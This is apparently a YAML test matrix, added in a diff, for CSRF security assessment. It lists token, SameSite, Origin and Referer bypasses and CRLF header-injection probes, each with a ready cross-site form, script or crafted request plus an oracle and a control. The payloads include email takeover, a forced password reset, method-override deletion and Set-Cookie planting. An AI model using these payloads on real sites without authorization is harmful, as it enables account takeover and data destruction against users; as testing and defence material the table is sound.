@@ -1,0 +1,159 @@
+# CSRF defence matrix: for one state-changing endpoint, decide which of token,
+# SameSite and Origin actually gates it, and which single arm is forgeable.
+# Used by the csrf recipe `matrix` stage (class-scoped: one row per arm).
+table: csrf/defenses
+class: csrf
+kind: matrix
+checked: "2026-11-27"
+note: >-
+  The false negative this table prevents: a session cookie with no SameSite
+  attribute is not "protected by Lax". Chrome treats it as Lax AND still ships
+  the Lax+POST exception, so a top-level cross-site POST is authenticated while
+  the cookie is at most 2 minutes old. A tester who tests late, or who takes the
+  missing attribute as a defence, records "Lax blocks POST" and misses the one
+  window that works. The proof is a pair: succeeds under 120 s, fails after it.
+  The last three rows are header-injection sinks, because CRLF in Set-Cookie is
+  how a double-submit token gets planted (the corpus has no separate table).
+source: "https://www.chromium.org/updates/same-site/faq/; https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions; https://portswigger.net/web-security/csrf/bypassing-token-validation (all accessed 2026-11-27)"
+rows:
+  - id: token-absent
+    when: "workflow.token_required == false and profile.same_site == 'none'"
+    do: 'cross-site page: <form action="https://TARGET/account/email" method="POST"><input name="email" value="attacker@example.org"></form><script>document.forms[0].submit()</script>'
+    oracle: 'a fresh login as the test user reads back email=attacker@example.org, and the POST response is the post-action page rather than a login redirect'
+    control: 'a sibling endpoint known to be tokenless (newsletter subscribe, or the logout form) accepts the same cross-site POST and changes state, proving the harness delivers a cookie-bearing cross-site POST at all'
+    proves: 'the action is authenticated by an ambient cookie alone, so the class applies without any token analysis'
+    source: "https://portswigger.net/web-security/csrf/bypassing-token-validation (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: token-not-bound-to-session
+    when: "workflow.token_required == true and workflow.token_binding_broken == true"
+    do: 'log in as attacker, copy the token from the attacker form, then replay it under the victim session: POST /account/email with Cookie: <victim session> and body email=attacker@example.org&csrf_token=<attacker token>'
+    oracle: '200 and the victim email changes, so a token issued to a different session is accepted'
+    control: 'the victim own token under the victim session returns 200 and changes the same field, proving the request shape and the readback are correct and the 403 case would be meaningful'
+    proves: 'the token is a global pool rather than a per-session synchroniser; swap the token only, never the session, so the differential is the token'
+    source: "https://portswigger.net/web-security/csrf/bypassing-token-validation (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: token-double-submit-unissued
+    when: "workflow.token_required == true and workflow.double_submit == true"
+    do: 'plant the cookie from a sibling host that can set Domain=.TARGET (staging.TARGET, or any XSS/CRLF primitive): Set-Cookie: csrf=attackerchosen; Domain=.TARGET; Path=/. Then POST the action with Cookie: csrf=attackerchosen and body csrf_token=attackerchosen'
+    oracle: '200 and the action executes with a token value the server never issued and holds no record of'
+    control: 'the server-issued pair (cookie and hidden field from the same rendered form) returns 200, proving the check is cookie-versus-body and not a server-side record'
+    proves: 'double-submit is only as strong as cookie integrity; a __Host- prefixed cookie with no Domain closes it'
+    source: "https://portswigger.net/web-security/csrf/bypassing-token-validation (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: token-empty-or-duplicated
+    when: "workflow.token_required == true"
+    do: 'four variants on the same action: (a) delete the token parameter entirely, (b) send csrf_token= with an empty value, (c) send the valid token in the body and a different value in the query string, (d) change POST to GET and put the token in the query'
+    oracle: 'any variant returns 200 and the state readback changes where the tokenless POST returned 403'
+    control: 'the untouched POST with the valid token returns 200 and changes state, proving the action works and the 403s are token-specific rather than a broken test account'
+    proves: 'which validation branch is missing: presence-only, emptiness, first-versus-last occurrence, or method scope'
+    source: "https://portswigger.net/web-security/csrf/bypassing-token-validation (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: samesite-lax-top-level-get
+    when: "profile.same_site == 'lax'"
+    do: 'cross-site page: <script>location="https://TARGET/account/transfer?to=attacker&amount=1"</script> (a top-level navigation; fetch is blocked by CORS, a navigation is not)'
+    oracle: 'the transfer executes and the balance readback via a separate GET shows the debit; the response is the post-action page, not /login'
+    control: 'pasting the same URL into an already-authenticated tab performs the action, proving GET mutates state at all; if it 405s there, the row closes'
+    proves: 'a state-changing GET is reachable under Lax, so method routing is the missing half of the defence'
+    source: "https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: samesite-lax-plus-post-120s
+    when: "profile.same_site == 'unset'"
+    do: 'arm 1: within the attack page, force a fresh session cookie by a top-level navigation to an endpoint that re-issues it (POST /login with the test credentials, or any Set-Cookie refresh); arm 2: immediately, cross-site form POST to the state-changing action; arm 3: repeat arm 2 at 121 s after the Set-Cookie, same page, same cookie'
+    oracle: 'arm 2 is authenticated and the action takes effect while the cookie is at most 120 s old, AND arm 3 at 121 s returns 403 or the login page. The difference between the two arms is the finding'
+    control: 'an endpoint whose cookie is explicitly SameSite=None succeeds at both timings, proving the two timings are comparable; if both arms here succeed the cookie is None or absent (row token-absent), not unset'
+    proves: 'the Lax+POST exception is live: Chrome sends a cookie that does not specify SameSite on a top-level cross-site POST while it is at most 2 minutes old, so the missing attribute is not a defence for a fresh session (VERIFIED, Chromium FAQ wording)'
+    source: "https://www.chromium.org/updates/same-site/faq/ (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: samesite-strict-onsite-gadget
+    when: "profile.same_site == 'strict'"
+    do: 'find a client-side redirect that takes its target from a parameter (location = params.get("next"), a hash router, a postMessage navigation), then chain: cross-site navigation -> /gadget?next=/account/email%3Femail%3Dattacker%40example.org'
+    oracle: 'the second hop is authenticated (Strict cookie attached) and the action executes; the same chain through a server-side 302 does not carry the cookie'
+    control: 'opening the gadget URL directly in a logged-in tab navigates as expected (the gadget fires), while the server-side redirect variant arrives unauthenticated, proving the gadget is client-side'
+    proves: 'Strict falls to any on-site navigation gadget; the client-side versus server-side asymmetry is the discriminator, not the response code'
+    source: "https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: origin-null-accepted
+    when: "workflow.origin_check_missing == true"
+    do: 'repeat the state change three ways: Origin: null; Origin and Referer both omitted (sandboxed iframe without allow-same-origin, or a direct request with the header removed); Origin: https://TARGET'
+    oracle: 'Origin: null or the header-less variant returns 200 and the state changes, the same outcome as the canonical origin'
+    control: 'Origin: https://TARGET succeeds while Origin: https://attacker.test is refused, proving an Origin check exists and only the null/absent case slips past it'
+    proves: 'INFERRED from the Fetch Standard opaque-origin serialization (sandboxed iframe and data: URLs send Origin: null); the null acceptance itself is only a finding once the state change is read back'
+    source: "https://fetch.spec.whatwg.org/#origin-header (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: referer-omitted-fail-open
+    when: "workflow.origin_check_missing == true"
+    do: 'send the state-changing POST with no Referer and no Origin: use <a href="https://TARGET/account/email" rel="noreferrer"> or a sandboxed iframe. Do not use meta refresh, which keeps the Referer and hides the fail-open'
+    oracle: 'the action proceeds with both headers absent, so the Referer check fails open rather than closed'
+    control: 'the same POST with Referer: https://attacker.test is refused, proving a Referer check exists and only the absent case passes it'
+    proves: 'a missing Referer is normal (policy, privacy tools), so it is only a weakness when the request is accepted without it'
+    source: "https://portswigger.net/web-security/csrf/bypassing-token-validation (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: json-text-plain-enctype
+    when: "parser.accepts_simple_requests == true"
+    do: '<form action="https://TARGET/api/reset_password" method="POST" enctype="text/plain"><input name=''{"password":"pwned","dummy":"'' value=''"}'']></form><script>document.forms[0].submit()</script>'
+    oracle: 'the password changes; the body the browser actually sent is {"password":"pwned","dummy":"="}, valid JSON whose dummy key absorbs the mandatory equals sign'
+    control: 'the same JSON posted same-origin with Content-Type: application/json and a valid session changes the password, proving the body shape and handler are right'
+    proves: 'a JSON-only endpoint that also accepts text/plain is forgeable without a CORS preflight; requiring application/json (415 otherwise) is the kill'
+    source: "https://book.jorianwoltjer.com/web/client-side/cross-site-request-forgery-csrf (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: method-override-to-destructive
+    when: "workflow.override_accepted == true"
+    do: 'simple form POST /resource/42?_method=DELETE with no token; repeat with header X-HTTP-Method-Override: DELETE and with a hidden input _method=DELETE, against the route whose plain POST needs a token'
+    oracle: 'the resource is gone on a fresh GET although the plain POST was rejected by the token filter'
+    control: 'the genuine DELETE /resource/42 with the valid token returns 204 and the readback confirms removal, proving the destructive path and the readback work'
+    proves: 'the token filter runs before override resolution, so an overridden verb reaches a handler that skips it'
+    source: "https://symfony.com/doc/current/routing.html (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: cors-readable-token
+    when: "workflow.cors_readable == true"
+    do: 'from the attacker origin: fetch("https://TARGET/api/me",{credentials:"include"}).then(r=>r.json()) and read the token field, or fetch the form page and parse the hidden input'
+    oracle: 'the response body is readable cross-origin and contains the CSRF token, so the token can be fetched per victim'
+    control: 'the same-origin fetch reads the token (it is there) and Origin: https://attacker.test receives no Access-Control-Allow-Origin, proving the block is CORS and not a network error'
+    proves: 'the CSRF defence collapses when the token endpoint is CORS-readable with credentials; this is a chained finding, not a standalone CORS report'
+    source: "https://portswigger.net/web-security/cors (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: login-csrf
+    when: "workflow.login_form_cross_site == true"
+    do: 'cross-site: <form action="https://TARGET/login" method="POST"><input name="user" value="attacker@example.org"><input name="pass" value="<attacker password>"></form><script>document.forms[0].submit()</script>'
+    oracle: 'the victim browser is authenticated as the attacker: GET /account shows the attacker email, so data the victim enters next lands in the attacker account'
+    control: 'the same POST same-origin logs in successfully, proving the credentials and form shape are valid and the cross-site 403 (if any) is origin-specific'
+    proves: 'login CSRF is a separate finding from ordinary CSRF: the victim privileges are not inherited, the attacker gains the victim data instead'
+    source: "https://community.owasp.org/attacks/csrf (accessed 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: hdr-inject-setcookie-toss
+    when: "workflow.token_required == true and workflow.double_submit == true"
+    do: 'GET /?next=/x%0d%0aSet-Cookie:%20csrf=attackerchosen;%20Path=/ HTTP/1.1 (or the endpoint that reflects a parameter into Set-Cookie), then submit the double-submit action with Cookie: csrf=attackerchosen and body csrf_token=attackerchosen'
+    oracle: 'the response carries a second Set-Cookie the application never intended, and the planted value is accepted by the token comparison'
+    control: 'the same parameter with a benign marker reflects in the body or Location but not as a header, proving the sink reflects and only the CRLF bytes are filtered'
+    proves: 'CRLF in a reflected header value is the planting primitive for token-double-submit-unissued; without it the double-submit row needs a sibling-domain cookie scope'
+    source: "https://portswigger.net/research/crlf-powered-desync-attacks (2026-08-05); RFC 9112 s11.1"
+    checked: "2026-11-27"
+
+  - id: hdr-inject-location-split
+    do: 'GET /login?next=%2Fx%0d%0aX-Inj:%20yes HTTP/1.1 first, then GET /login?next=%2Fx%0d%0a%0d%0a<html>INJ</html> HTTP/1.1'
+    oracle: 'X-Inj appears as a real response header, then the injected HTML appears before the real body; a third variant yields a second status line for one request'
+    control: '?next=/xMARKER reflects MARKER in Location with no CRLF, proving the parameter reaches the Location sink'
+    proves: 'response splitting is still reachable through a Location sink; a framework that rejects CR/LF in header values (or encodes them) is the kill'
+    source: "https://portswigger.net/research/crlf-powered-desync-attacks (2026-08-05); RFC 9112 s11.1"
+    checked: "2026-11-27"
+
+  - id: hdr-inject-content-disposition
+    do: 'GET /download?file=report%22%0d%0aX-Inj:%20yes%0d%0a%22.pdf HTTP/1.1 - the %22 closes the quoted filename first, then CRLF starts a new header'
+    oracle: 'X-Inj: yes appears as a real response header, or Content-Disposition appears twice, or the body is replaced by injected content'
+    control: '?file=report.pdf returns a well-formed Content-Disposition with one header; ?file=rep%22ort.pdf shows whether the quote survives at all'
+    proves: 'class-level probe only: RFC 6266 quoting is verified, but the brief found no 2024-2026 CVE for this sink, so treat impact as UNVERIFIED'
+    source: "https://www.rfc-editor.org/rfc/rfc6266 (accessed 2026-11-27)"
+    checked: "2026-11-27"
